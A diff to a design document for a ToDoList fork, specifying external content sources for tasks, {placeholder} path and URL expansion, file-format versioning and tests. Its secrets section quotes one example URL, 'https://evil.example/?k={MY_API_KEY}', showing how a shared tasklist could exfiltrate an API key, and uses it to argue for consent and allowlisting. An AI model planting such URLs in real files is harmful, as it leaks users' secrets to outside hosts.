@@ -25,7 +25,9 @@ more precise terms:
 - **inline content** — the existing `COMMENTS` / `CUSTOMCOMMENTS` values stored in the
   `.tdl` file;
 - **annotation** — user notes stored in the `.tdl` file for a task whose content comes
-  from an external source.
+  from an external source;
+- **placeholder** — a `{name}` token inside an external path or URL that is replaced at
+  runtime from machine-local configuration (path aliases, parameters, secrets).
 
 In short: a *hybrid tasklist* is a tasklist that mixes inline tasks and tasks with
 external content sources. "External-content tasklist" or "content-source tasklist" are
@@ -147,46 +149,165 @@ is sufficient, and when content is intentionally not fetched.
 ### 1. Content descriptor
 
 Add a per-task content descriptor to `TODOITEM` (for example a `TASKCONTENTSOURCE`
-struct) and persist it in the `.tdl` XML. It should be small and metadata-only:
+struct) and persist it as two optional attributes on the `<TASK>` element. The initial
+shape is deliberately minimal and metadata-only:
 
-| Field | Meaning |
-|---|---|
-| type | `INLINE`, `FILE`, `FOLDER`, `URL`, `PLUGIN` |
-| location | relative/absolute path, URL, or plugin key |
-| format | optional content format hint (reuse `CONTENTFORMAT`/`cfComments`) |
-| options | provider-specific, e.g. recursive folder listing, include hidden, encoding, read-only |
-| label | optional display label/name for the source |
+| Persisted field | XML attribute | Meaning |
+|---|---|---|
+| type | `EXTCONTENTTYPE` | source kind: `LOCAL`, `LOCAL_FOLDER`, `WEB_URL` (later `PLUGIN`) |
+| path | `EXTCONTENTPATH` | unresolved path, URL or template; may contain `{placeholder}` tokens |
+
+`EXTCONTENTTYPE` and `EXTCONTENTPATH` are both optional and must exist together: a task
+with neither attribute is an inline task (there is no persisted `INLINE` value). A task
+with only one of them is invalid and should be treated as an unresolved source rather
+than silently repaired. Additional optional attributes (format hint, provider options,
+display label, read-only flag) can be added later when a concrete need appears; keeping
+the first stage to type + path avoids committing to option names before the providers
+exist.
+
+Rationale for keeping type and path separate (rather than deriving the type from a
+`file://` / `https://` scheme):
+
+- the type gives explicit provider dispatch and validation (for example `WEB_URL`
+  requires an `http(s)` URL, `LOCAL`/`LOCAL_FOLDER` require a local path) without
+  parsing the whole value;
+- the same scheme can hide different handling needs: a GitHub URL, a Wikipedia URL and
+  a generic page may deserve different providers or renderers, and a `WEB_URL` type
+  leaves room for that without a second scheme syntax;
+- `LOCAL` and `LOCAL_FOLDER` share a path syntax but have different capabilities
+  (read file vs enumerate children), which a single scheme cannot express cleanly;
+- a closed type enum keeps plugin dispatch and future versioning predictable, while the
+  path remains an opaque template (see placeholders below).
 
 Semantics:
 
-- **Inline:** no external source (or type `INLINE`); `sComments`/`customComments` are the
+- **Inline:** neither attribute is present; `sComments`/`customComments` are the
   task content exactly as today.
 - **External file/URL:** `sComments`/`customComments` are **local annotations** stored in
   the `.tdl`, not a copy of the source content. The source content is resolved separately.
-  Older versions that do not understand the descriptor will still show the annotations and
-  ignore the source.
+  Older versions that do not understand the attributes will still show the annotations
+  and ignore the source.
 - **Folder:** the source describes children to enumerate. The folder task itself may carry
   annotations; child rows are generated lazily and are not automatically saved into the
   `.tdl` (see folder section below).
 - **Combined display:** a task with external content can show source content read-only
   plus an editable annotations area. Inline tasks keep the single existing comments editor.
+- **Format:** initially the content format is inferred from the provider and the path or
+  response content type; `COMMENTSTYPE` continues to describe the annotation format. A
+  future optional `EXTCONTENTFORMAT` can override the inferred format.
 
-A minimal XML shape could be:
+A minimal XML shape:
 
 ```xml
-<TASK>
-  <CONTENTSOURCE TYPE="FILE" LOCATION="notes\plan.md" FORMAT="PLAIN_TEXT" READONLY="1" />
+<TASK EXTCONTENTTYPE="LOCAL" EXTCONTENTPATH="{dropbox}/shoppinglist/groceries.txt">
   <COMMENTS>local annotation stored in the tasklist</COMMENTS>
   ...
 </TASK>
 ```
 
-Exact element/attribute names and whether options are child elements should follow the
-existing `TaskFile` conventions. This is a file-format change: update
-`TasklistSchemaDef.h`, `TaskFile`, `TODOITEM` copy/equality, `CToDoCtrlData`, export/import
-helpers and bump the format version (AGENTS.md invariant 7). `TaskFile` copy/merge paths
-must copy the descriptor with the task and must not treat resolved content as inline
-content.
+A web source uses the same pair, for example
+`EXTCONTENTTYPE="WEB_URL" EXTCONTENTPATH="https://example.com/page"`.
+
+Exact attribute names and ordering should follow the existing `TaskFile` conventions.
+This is a file-format change: update `TasklistSchemaDef.h`, `TaskFile`, `TODOITEM`
+copy/equality, `CToDoCtrlData`, export/import helpers and the custom-attribute code
+(AGENTS.md invariant 7). The initial stage intentionally does **not** bump `FILEFORMAT`
+(see [Fork file-format versioning](#fork-file-format-versioning)); the consequences of
+that deviation are documented there. `TaskFile` copy/merge paths must copy the descriptor
+with the task and must not treat resolved content as inline content.
+
+### Local file locations and machine-independent placeholders
+
+A source path or URL can contain `{name}` placeholders that are expanded at runtime from
+machine-local configuration. This generalises the alias idea to file paths and URLs
+alike:
+
+```text
+EXTCONTENTTYPE="LOCAL"    EXTCONTENTPATH="{dropbox}/shoppinglist/groceries.txt"
+EXTCONTENTTYPE="WEB_URL"  EXTCONTENTPATH="https://api.example.com/items?key={MY_API_KEY}"
+```
+
+The `.tdl` stores only the unresolved template; the expanded value is never persisted.
+The earlier `alias::relative/path` draft is superseded: `{name}` works as a prefix or
+embedded anywhere, can be combined with other placeholders in the same value, and has no
+URI-scheme ambiguity (`alias::` could only appear at the start and could not carry
+parameters).
+
+A file source location therefore supports three forms, in order of portability:
+
+1. **Placeholder path:** `{dropbox}/shoppinglist/groceries.txt`, where `dropbox` is a
+   per-machine alias for a local root folder.
+2. **Tasklist-relative path:** `notes\plan.md`, resolved relative to the tasklist folder
+   so a folder copied with its tasklist remains portable.
+3. **Absolute path:** `C:\...`, allowed only with an explicit machine-specific warning
+   and never generated by default.
+
+The placeholder form is the preferred way to reference cloud-synced data because the
+`.tdl` stores only `{dropbox}/shoppinglist/groceries.txt`, while each machine resolves
+`dropbox` to its own local root (for example `C:\Cloud\MyData`).
+
+#### Placeholder syntax and rules
+
+- `{name}` where `name` matches `[A-Za-z][A-Za-z0-9_.-]*`, matched case-insensitively.
+- Literal braces are escaped as `{{` and `}}` (Windows filenames may legally contain `{}`
+  and URLs may contain percent-encoded braces).
+- Expansion is a single pass: placeholder values are not re-expanded, so a value cannot
+  introduce another placeholder or loop. Unclosed `{`, malformed names and unknown names
+  produce an explicit unresolved/needs-configuration state; never fall back to the
+  literal text, a relative path or a URL.
+- Expansion happens only when resolving content, never on load/save, and only inside
+  `EXTCONTENTPATH` (not in titles, comments or `EXTCONTENTTYPE`).
+- For `WEB_URL`, substituted values are percent-encoded (path/query safe) by default; a
+  raw form (for example `{!name}`) can be added later if a URL needs unencoded reserved
+  characters. For `LOCAL`/`LOCAL_FOLDER`, values are used literally.
+- Relative paths accept `/` and `\`, are normalised, and reject `..` traversal outside
+  the alias root. When a local path template begins with a path-alias placeholder, the
+  resolved canonical full path is checked to stay under that alias's root; the resolver
+  returns the canonical path for cache/invalidation while the `.tdl` keeps the template.
+
+#### Placeholder configuration
+
+Placeholders are machine-local configuration stored in the per-machine INI introduced by
+[GEN-019](GEN-019-per-machine-ini-config.md), for example:
+
+```ini
+[ContentPlaceholders]
+dropbox=C:\Cloud\MyData
+google_drive=C:\Cloud\GoogleDrive
+MY_API_KEY=...
+```
+
+Splitting path aliases and parameters into separate sections (or a separate secure store
+for secrets) is recommended once secret placeholders are supported: path aliases are
+roots subject to traversal checks and can be shown/tested in Preferences, while
+parameters/secrets are opaque values that must not be logged or displayed. A single map
+is acceptable for the first stage if only path aliases are supported.
+
+The map never travels with the `.tdl`; only the template is stored there. A missing
+placeholder shows an unresolved/needs-configuration state with an action to define it,
+and must not silently fall back to an unrelated path or URL. The Preferences UI can
+manage placeholders (add/edit/remove and test resolution); optional auto-suggestions
+for well-known cloud folders are fine, but explicit machine-local mapping is the source
+of truth. Cloud "Files On-Demand" placeholders may trigger a download on read, so the
+resolver must still enforce size/timeout/status handling.
+
+#### Secrets and URL safety
+
+A placeholder can hold a secret (API key, token), as in the `WEB_URL` example above.
+That introduces risks beyond path aliases:
+
+- Plain INI is not a secure secret store. Prefer Windows Credential Manager or an
+  encrypted store for secret placeholders, or at minimum warn and keep them
+  machine-local and unsynced.
+- A shared `.tdl` could reference a secret placeholder inside an attacker-controlled URL
+  (for example `https://evil.example/?k={MY_API_KEY}`) and leak the value when the URL is
+  fetched. Never auto-fetch URLs on tasklist open; require explicit user action/consent
+  before the first fetch of a source; show the resolved host (not the secret) and warn
+  when a URL template references a secret placeholder; optionally require host
+  allowlisting for secret-bearing URLs.
+- Never log resolved values or include them in error text. Cache/invalidation keys
+  should use the unresolved template (or a hash) rather than the expanded secret, and
+  resolved content must not be written back into `COMMENTS`.
 
 ### Relationship to existing `CUSTOMCOMMENTS` / `COMMENTSTYPE`
 
@@ -273,6 +394,41 @@ For a writable local text file:
   changed;
 - never auto-write back to a URL or a source the provider marks read-only.
 
+### Metadata and timestamp semantics
+
+A task's `dateCreated` and `dateLastMod` are **tasklist** metadata. They are persisted in
+the `.tdl`, participate in modified tracking/undo/equality, drive filters, sorting, info
+tips, CSV/XML export and the `TDCS_USELATESTLASTMODIFIED` calculation
+(`Core/ToDoList/TDLTaskCtrlBase.cpp:3340-3345`,
+`Core/ToDoList/ToDoCtrlDataUtils.cpp:3201-3208`, `3882`, `3912`, `5532-5537`). They should not silently
+become file metadata:
+
+- **Default:** the standard `Created` / `Last Modified` columns continue to show task
+  state, not source state. Reading or refreshing external content must not change task
+  dates or mark the task modified.
+- **Source metadata:** expose separate content columns/attributes, for example
+  `Content Created`, `Content Modified`, `Content Size`, `Content Status` (and optionally
+  `Content Source`/`Content Path`), resolved/cached from the source. These are
+  configurable through the normal column visibility UI. `Last Modified By` remains the
+  task user; source author/time is separate.
+- **Special cases:** the Home Folder view currently sets the synthetic task's last
+  modified date to the file mtime because its rows *are* files. That is reasonable for a
+  read-only vault view but not for a real hybrid tasklist where the same task can also
+  have annotations, task dates and workflow fields.
+- **Optional override:** if users want file dates in the standard date columns for a
+  pure vault/file tasklist, make it an explicit tasklist/view option (for example
+  “date columns show content dates”) and apply it consistently to display, sorting,
+  filtering and export, not only to column painting. Keep task dates as the default for
+  mixed tasklists.
+- **Change detection:** a changed source mtime should update the cached `Content Modified`
+  metadata/status (and optionally show a change indicator), but should not rewrite
+  `dateLastMod` or mark the `.tdl` modified. Editing a local file should not mark the
+  tasklist modified unless annotations or task metadata changed.
+
+Whether to show source dates in the standard columns is therefore configurable in
+principle, but separate columns are the recommended default because they keep task
+semantics and source semantics unambiguous.
+
 ### 4. Folder source and lazy children (the hard part)
 
 A folder source means expanding a task opens the folder and lists its contents as tasks
@@ -333,15 +489,18 @@ Folder-specific rules:
 
 ### 6. Backward compatibility and portability
 
-- Older versions ignore the new source element and see only inline content or local
-  annotations; document that external content will not appear there.
+- Older versions ignore the new attributes and see only inline content or local
+  annotations; document that external content will not appear there, and that an older
+  version may drop the attributes when it saves.
 - New versions reading an older `.tdl` see inline tasks unchanged.
 - Relative source paths should resolve relative to the tasklist folder (or a configured
   base/home folder) so tasklists remain portable across machines; absolute paths and URLs
   follow the same portability caveats as other paths
   ([GEN-010](GEN-010-shared-ini-session-state.md), [GEN-019](GEN-019-per-machine-ini-config.md)).
-- Format version bump and migration tests are required. Do not add a fallback that
-  silently copies external content into `COMMENTS` on save.
+- The initial stage does not bump `FILEFORMAT`: older versions open the file and ignore
+  the attributes, but their save path drops them (see Fork file-format versioning).
+  Migration tests apply once fork-format semantics are introduced. Do not add a fallback
+  that silently copies external content into `COMMENTS` on save.
 
 ### Fork file-format versioning
 
@@ -356,10 +515,38 @@ modified save (`Core/ToDoList/ToDoCtrl.cpp:4444-4467`), not the schema version.
 A value such as `FILEFORMAT="12-BT"` would be parsed as 12 by both the fork and upstream
 code (`_ttoi` stops at the non-digit), so it would not mark the file as newer and would
 not stop an older upstream build from opening and saving it. Since an older build drops
-unknown task elements when it rebuilds the file, that can silently discard fork-only
-fields.
+unknown task elements and attributes when it rebuilds the file, that can silently
+discard fork-only fields.
 
-Recommended approach for this fork:
+#### Initial policy: do not bump FILEFORMAT yet
+
+For the first stage we keep `FILEFORMAT` at the upstream value and add only the optional
+`EXTCONTENTTYPE`/`EXTCONTENTPATH` attributes. Consequences:
+
+- Older builds open the file normally, ignore the unknown attributes and render the task
+  as inline (annotations only). That keeps old versions usable and matches the
+  backward-compatibility goal.
+- On save, an older build's `CTaskFile` writer emits only fields it knows, so the two
+  attributes are dropped; annotations remain and the external-source links are lost in
+  that round-trip. This is accepted for the initial stage and must be documented, and it
+  is why a later fork-format bump may still be needed when data preservation matters.
+- Newer builds read older files unchanged.
+
+#### Are unknown XML attributes dropped on re-save?
+
+Not universally. Generic XML tooling that parses into a DOM and serialises the same tree
+preserves unknown elements and attributes (subject to namespace and whitespace rules).
+Schema-driven tools that deserialise into a fixed object model and re-serialise from it
+drop anything the model does not represent. ToDoList's `CTaskFile` is the second kind:
+it reads into `TODOITEM` and writes from it, so unknown attributes are not retained.
+Preserving them would require keeping unrecognised attributes per task and re-emitting
+them on save; that is a possible compatibility hardening, but it is separate from this
+feature and has its own risks (stale data, ordering, namespaces). So dropping unknown
+attributes on re-save is common in schema-bound tools, not a requirement of XML.
+
+#### Later hardening: fork format options
+
+The following options remain for when data preservation or upstream isolation matters:
 
 - Keep the upstream `FILEFORMAT` meaning and number for upstream-compatible changes, and
   record a separate fork marker (for example `BTDLFORMAT` or `UPSTREAMFILEFORMAT`) for
@@ -393,6 +580,9 @@ Recommended approach for this fork:
   large files, network shares and symlink loops.
 - **URL safety/privacy:** user consent/allowlist, timeouts, size limits, untrusted HTML
   rendering/sanitization, offline behavior and cache leakage.
+- **Placeholder/secret safety:** a placeholder may expand to a secret; plain INI storage,
+  shared tasklists referencing secret-bearing URLs, logs, error messages and cache keys
+  must be handled explicitly.
 - **Folder expansion complexity:** transient tasks leaking into save/undo/export, stable
   IDs, filters/sorting and refresh/selection behavior.
 - **Plugin expectations:** existing plugins expect synchronous comments strings; changing
@@ -400,15 +590,18 @@ Recommended approach for this fork:
 
 ## Suggested implementation stages
 
-1. **Resolver seam + local file source + Home usage:** add runtime content descriptor,
-   provider interface, cache and local-file provider; make `TDLHomeFolder` stop eager
+1. **Resolver seam + local file source + placeholder map + Home usage:** add runtime content
+   descriptor, provider interface, cache, local-file provider and the per-machine
+   `{placeholder}` resolution map; make `TDLHomeFolder` stop eager
    `LoadTextFile()`/`SetTaskComments()` and resolve content on selection. No `.tdl` format
    change. This fixes the Home preview size limit and enables Home-only INI diff
    highlighting.
-2. **Persisted file/URL sources + annotations:** add descriptor to `TODOITEM`/XML/schema
-   and format version; file/URL providers read-only; annotations stored in `COMMENTS`;
-   comments UI shows source vs annotations; cache/invalidation; consumer policies for
-   search/export/plugins.
+2. **Persisted file/URL sources + annotations + source metadata columns:** add
+   `EXTCONTENTTYPE`/`EXTCONTENTPATH` to `TODOITEM`/XML/schema (no `FILEFORMAT` bump
+   initially); file/URL providers read-only; annotations stored in `COMMENTS`; comments UI
+   shows source vs annotations; add separate content metadata columns/status;
+   cache/invalidation; placeholder expansion for local paths and URLs; consumer policies
+   for search/export/plugins.
 3. **Async URL/cache status:** background fetching, loading/error/stale/offline states,
    size/timeouts and refresh action.
 4. **Editable local text files:** write-back, encoding/BOM, conflict detection, backup and
@@ -419,8 +612,15 @@ Recommended approach for this fork:
 
 ## Tests and verification notes
 
-- Unit tests for descriptor XML round-trip, format version/migration, copy/merge/undo
-  equality, and no modified flag/undo entry on content resolution.
+- Unit tests for `EXTCONTENTTYPE`/`EXTCONTENTPATH` XML round-trip, the both-or-neither
+  invariant, copy/merge/undo equality, and no modified flag/undo entry on content
+  resolution.
+- Compatibility tests: an older-style reader ignores the attributes; document/verify the
+  current save path drops unknown attributes (and that annotations survive); format
+  version/migration tests once a fork format is introduced.
+- Placeholder tests: expansion in local paths and URLs, `{{`/`}}` escaping, unknown and
+  malformed placeholders, single-pass/no recursion, percent-encoding for `WEB_URL`,
+  traversal rejection outside an alias root, and no secrets in logs or error text.
 - Resolver tests: local file load/size limit/missing/mtime invalidation, cache clearing on
   reload/delete, URL timeout/error/stale cache (with a stub provider), no network on
   tasklist open.
@@ -445,6 +645,9 @@ Recommended approach for this fork:
 | File format enum and numeric parsing | `Core/ToDoList/TaskFile.h:42-54`, `Core/ToDoList/TaskFile.cpp:408`, `1228`, `1447-1454`, `Core/ToDoList/ToDoCtrl.cpp:484-496` |
 | File revision counter | `Core/ToDoList/ToDoCtrl.cpp:4444-4467`, `7691` |
 | Newer-format read-only handling | `Core/ToDoList/ToDoCtrlMgr.cpp:858`, `882` |
+| Task created/modified column semantics | `Core/ToDoList/TDLTaskCtrlBase.cpp:3340-3345`, `Core/ToDoList/ToDoCtrlDataUtils.cpp:3201-3208`, `Core/ToDoList/ToDoitem.cpp:1317`, `1418` |
+| HomeFolder file metadata as custom attributes | `Core/ToDoList/TDLHomeFolder.cpp:327-357`, `416-434`, `481-525`, `Core/ToDoList/TDCMsg.h:12-16` |
+| Per-machine config for placeholders | [GEN-019](GEN-019-per-machine-ini-config.md) |
 | Comments control selected-task flow | `Core/ToDoList/ToDoCtrl.cpp:1144` |
 | View/comment consumers | `Core/ToDoList/TDLTaskCtrlBase.cpp:2591-2677` |
 | Search/filter matching | `Core/ToDoList/ToDoCtrlDataUtils.cpp:381`, `762`, `907` |
